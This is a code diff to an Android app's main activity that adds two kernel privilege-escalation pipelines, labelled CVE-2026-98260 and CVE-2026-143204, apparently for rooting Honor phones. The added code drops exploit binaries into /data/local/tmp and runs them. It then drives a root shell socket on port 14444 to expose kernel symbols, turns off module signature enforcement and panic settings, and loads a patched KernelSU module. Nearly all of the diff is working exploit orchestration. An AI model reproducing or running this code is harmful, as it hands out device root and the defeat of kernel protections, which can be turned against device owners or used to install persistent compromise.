@@ -524,7 +524,13 @@ public final class MainActivity extends ComponentActivity implements UiActions {
             }
 
             if (route == ExploitChoice.CVE_98260) {
-                runCve98260Pipeline(kernel);
+                if (kernel.contains("g853eb7b6b965")) {
+                    runCve98260EliPipeline(kernel);
+                } else {
+                    runCve98260Pipeline(kernel);
+                }
+            } else if (route == ExploitChoice.CVE_143204) {
+                runCve143204Pipeline(kernel);
             } else if (route == ExploitChoice.CVE_99491) {
                 runCve99491Pipeline(kernel);
             } else {
@@ -1256,6 +1262,245 @@ public final class MainActivity extends ComponentActivity implements UiActions {
         if (v.contains("g928d1bb4f1d7")) return "109";
         if (v.contains("ge186062ea75f")) return "115";
         return "117";
+    }
+
+    private int managerUapiForUar() {
+        String key = manager.getKey();
+        if ("kernelsu".equals(key)) return 5;   // v3.3.1
+        if ("sukisu".equals(key)) return 7;     // v4.3.0-r2
+        if ("finasu".equals(key)) return 7;     // v1.8.2
+        return 6;
+    }
+
+    private String execRootSocket(String cmd, int timeoutMs) {
+        try (java.net.Socket socket = new java.net.Socket()) {
+            socket.connect(new java.net.InetSocketAddress("127.0.0.1", 14444), 3000);
+            socket.setSoTimeout(timeoutMs);
+            java.io.OutputStream out = socket.getOutputStream();
+            out.write((cmd + "\n").getBytes(StandardCharsets.UTF_8));
+            out.flush();
+            socket.shutdownOutput();
+            java.io.ByteArrayOutputStream buf = new java.io.ByteArrayOutputStream();
+            byte[] chunk = new byte[4096];
+            int n;
+            while ((n = socket.getInputStream().read(chunk)) > 0) {
+                buf.write(chunk, 0, n);
+            }
+            return buf.toString(StandardCharsets.UTF_8.name());
+        } catch (Throwable t) {
+            throw new IllegalStateException("root socket 14444 失败：" + t.getMessage());
+        }
+    }
+
+    private void logTimerProgress(String delta) {
+        for (String line : delta.split("\\r?\\n")) {
+            String t = line.trim();
+            if (t.isEmpty()) continue;
+            if (t.contains("[fake]") || t.contains("[ksu]") || t.contains("KSU_")
+                    || t.contains("hit=") || t.contains("fake cred")
+                    || t.contains("panic_on_warn") || t.contains("parking")
+                    || t.contains("kernel profile") || t.contains("late-load")
+                    || t.contains("[-]") || t.contains("[+]")) {
+                log("  " + (t.length() > 220 ? t.substring(0, 220) + "…" : t));
+            }
+        }
+    }
+
+    private void runCve98260EliPipeline(String kernel) throws Exception {
+        stage("准备 CVE-2026-98260 组件");
+        String pkg = manager.getPackageName();
+        String pmPath = shell("pm path " + pkg + " 2>/dev/null || true").trim();
+        if (!pmPath.contains("package:")) {
+            throw new IllegalStateException("98260 late-load 需要已安装的 "
+                    + manager.getDisplayName() + " 管理器，请先在 02 安装管理器");
+        }
+        String dir = "/data/local/tmp/honor-98260-eli";
+        shell("mkdir -p " + dir + " && chmod 755 " + dir);
+        String parked = probe("pidof timer 2>/dev/null").trim();
+        if (!parked.isEmpty()) {
+            throw new IllegalStateException("检测到已有 98260 timer 进程（pid " + parked
+                    + "）；一次开机只能执行一次，请重启设备后再试");
+        }
+        stageAsset("98260/timer-5.15.194-ELI", dir + "/timer", "755");
+
+        stage("执行 CVE-2026-98260 凭证链");
+        String start = shell("cd " + dir + " && rm -f timer.log && ("
+                + "WYSSE_MANAGER_PKG='" + pkg
+                + "' /system/bin/setsid ./timer fake > timer.log 2>&1 </dev/null &) && echo STARTED");
+        if (!start.contains("STARTED")) {
+            throw new IllegalStateException("98260 timer 启动失败");
+        }
+        long deadline = System.currentTimeMillis() + 15 * 60 * 1000L;
+        int seen = 0;
+        boolean loaded = false;
+        boolean parkedFailed = false;
+        while (System.currentTimeMillis() < deadline) {
+            Thread.sleep(1500);
+            String all = probe("cat " + dir + "/timer.log 2>/dev/null");
+            if (all == null) all = "";
+            if (all.length() > seen) {
+                String delta = all.substring(seen);
+                seen = all.length();
+                logTimerProgress(delta);
+                if (all.contains("KSU_LOADED")) {
+                    loaded = true;
+                    break;
+                }
+                if (all.contains("parking without reap")) {
+                    parkedFailed = true;
+                    break;
+                }
+                if (all.contains("kernel profile not matched")) break;
+            }
+        }
+        if (!loaded) {
+            throw new IllegalStateException(parkedFailed
+                    ? "98260 已停放进程，无法继续；请完整重启设备后再试"
+                    : "98260 等待 root 超时或 kernel profile 不匹配，请重启设备后再试");
+        }
+        boolean moduleLive = shell(
+                "grep -qi kernelsu /proc/modules && echo LIVE || echo OFF").contains("LIVE");
+        if (!moduleLive) throw new IllegalStateException("98260 late-load 后未检测到 kernelsu 模块");
+
+        stage("初始化 " + manager.getDisplayName() + " 用户态");
+        String grant = initializeKernelSU();
+        log(grant.trim());
+    }
+
+    private void logUarProgress(String delta) {
+        for (String line : delta.split("\\r?\\n")) {
+            String t = line.trim();
+            if (t.isEmpty()) continue;
+            if (t.contains("STAGEA_READY") || t.contains("PWN_SUCCESS")
+                    || t.contains("PWN_FAILED") || t.contains("STEP_ALL_FAILED")
+                    || t.contains("QUARANTINE") || t.contains("RACEPOST root=1")
+                    || t.contains("STEPCAPS") || t.contains("STEPBTRIGGER")
+                    || t.contains("STEP ROOT") || t.contains("STAGE A")) {
+                log("  " + (t.length() > 220 ? t.substring(0, 220) + "…" : t));
+            }
+        }
+    }
+
+    private void runCve143204Pipeline(String kernel) throws Exception {
+        stage("准备 CVE-2026-143204 组件");
+        String existing = probe("pidof pwn_stage 2>/dev/null").trim();
+        if (!existing.isEmpty()) {
+            throw new IllegalStateException("检测到已有 143204 pwn_stage 进程（pid " + existing
+                    + "）；一次开机只能执行一次，请重启设备后再试");
+        }
+        String base = "/data/local/tmp";
+        String uarDir = base + "/honor-143204";
+        shell("mkdir -p " + uarDir + " && chmod 755 " + uarDir);
+        stageAsset("uar/pwn_stage-5.15.194-PGS", base + "/pwn_stage", "755");
+        stageAsset("uar/root_payload-5.15.194-PGS", base + "/root_payload", "755");
+        stageAsset("uar/ko_patch", WORK + "/ko_patch_uar", "755");
+        stageAsset("uar/ksu-uar-5.15.194-PGS.ko", WORK + "/ksu-uar.ko", "644");
+        shell("rm -f /data/local/tmp/pwn_auto.log /data/local/tmp/SLIDE_FLAG /data/local/tmp/ROOTED_FLAG");
+
+        stage("执行 CVE-2026-143204 竞态提权");
+        String start = shell("cd /data/local/tmp && ("
+                + "setsid env REBIRTH_SCAN=1 REBIRTH_TIMING=1 ./pwn_stage > pwn_auto.log 2>&1 < /dev/null &)"
+                + " && echo STARTED");
+        if (!start.contains("STARTED")) {
+            throw new IllegalStateException("143204 pwn_stage 启动失败");
+        }
+        long deadline = System.currentTimeMillis() + 6 * 60 * 1000L;
+        int seen = 0;
+        boolean success = false;
+        String terminal = "";
+        while (System.currentTimeMillis() < deadline) {
+            Thread.sleep(2000);
+            String all = probe("cat /data/local/tmp/pwn_auto.log 2>/dev/null");
+            if (all == null) all = "";
+            if (all.length() > seen) {
+                String delta = all.substring(seen);
+                seen = all.length();
+                logUarProgress(delta);
+                if (all.contains("PWN_SUCCESS")) {
+                    success = true;
+                    break;
+                }
+                if (all.contains("STEP_ALL_FAILED") || all.contains("PWN_FAILED")
+                        || all.contains("STAGEA_INVALID") || all.contains("QUARANTINE")) {
+                    terminal = all.contains("QUARANTINE") ? "QUARANTINE" : "FAILED";
+                    break;
+                }
+            }
+        }
+        if (!success) {
+            shell("pkill -x pwn_stage 2>/dev/null; pkill -x root_payload 2>/dev/null");
+            throw new IllegalStateException("143204 竞态未命中（"
+                    + (terminal.isEmpty() ? "超时" : terminal) + "），请完整重启设备后再试");
+        }
+        log("[+] 143204 竞态命中，root socket 应已就绪");
+
+        stage("导出本次开机 kallsyms");
+        String ksOut = null;
+        for (int attempt = 0; attempt < 5; attempt++) {
+            try {
+                ksOut = execRootSocket(
+                        "echo 0 > /proc/sys/kernel/kptr_restrict; "
+                                + "cat /proc/kallsyms > /data/local/tmp/hc_ks_live.txt; "
+                                + "chmod 666 /data/local/tmp/hc_ks_live.txt; "
+                                + "echo KSMEM_LINES=$(wc -l < /data/local/tmp/hc_ks_live.txt)", 60000);
+                break;
+            } catch (Throwable t) {
+                if (attempt == 4) throw t;
+                Thread.sleep(1000);
+            }
+        }
+        logImportantLines(ksOut, "");
+        if (!ksOut.contains("KSMEM_LINES=")) {
+            throw new IllegalStateException("143204 kallsyms 导出失败");
+        }
+
+        int uapi = managerUapiForUar();
+        stage("修补 143204 KernelSU 模块");
+        String vermagic = kernel + " SMP preempt mod_unload modversions aarch64";
+        String patchCmd = WORK + "/ko_patch_uar " + WORK + "/ksu-uar.ko "
+                + WORK + "/ksu-uar-patched.ko /data/local/tmp/hc_ks_live.txt '"
+                + vermagic + "' " + uapi + "; echo __RC=$?";
+        String patchOut = execRootSocket(patchCmd, 120000);
+        logImportantLines(patchOut, "");
+        if (!patchOut.contains("__RC=0")) {
+            throw new IllegalStateException("143204 ko_patch 失败");
+        }
+        String checkOut = execRootSocket("ls -l " + WORK + "/ksu-uar-patched.ko; echo __RC=$?", 10000);
+        if (!checkOut.contains("__RC=0")) {
+            throw new IllegalStateException("143204 修补后的模块不存在");
+        }
+
+        stage("加载 " + manager.getDisplayName() + " 模块");
+        String loadCmd = "echo 0 > /proc/sys/kernel/panic_on_oops 2>/dev/null; "
+                + "echo 0 > /proc/sys/kernel/hung_task_panic 2>/dev/null; "
+                + "echo 0 > /sys/module/module/parameters/sig_enforce 2>/dev/null; "
+                + "dmesg -c >/dev/null 2>&1; "
+                + "(setsid insmod " + WORK + "/ksu-uar-patched.ko > /data/local/tmp/hc_insmod.out 2>&1 < /dev/null &); "
+                + "echo INSMOD_STARTED";
+        String loadOut = execRootSocket(loadCmd, 30000);
+        if (!loadOut.contains("INSMOD_STARTED")) {
+            throw new IllegalStateException("143204 insmod 命令发送失败");
+        }
+        Thread.sleep(4000);
+        String mods = probe("grep -i kernelsu /proc/modules 2>/dev/null");
+        if (mods == null || mods.trim().isEmpty()) {
+            String ins = probe("cat /data/local/tmp/hc_insmod.out 2>/dev/null");
+            throw new IllegalStateException("143204 insmod 失败：" + ins.trim());
+        }
+        log("[*] modules: " + mods.trim());
+
+        stage("初始化 " + manager.getDisplayName() + " 用户态");
+        try {
+            String grant = initializeKernelSU();
+            log(grant.trim());
+        } catch (Throwable t) {
+            String su = probe("su -c id 2>/dev/null").trim();
+            if (!su.contains("uid=0(root)") || !su.contains("u:r:ksu:s0")) {
+                throw t;
+            }
+            log("[!] initializeKernelSU 失败但 su 可用：" + t.getMessage());
+            log("direct su identity: " + su.replace("\n", " | "));
+        }
     }
 
     private void runCve99491Pipeline(String kernel) throws Exception {
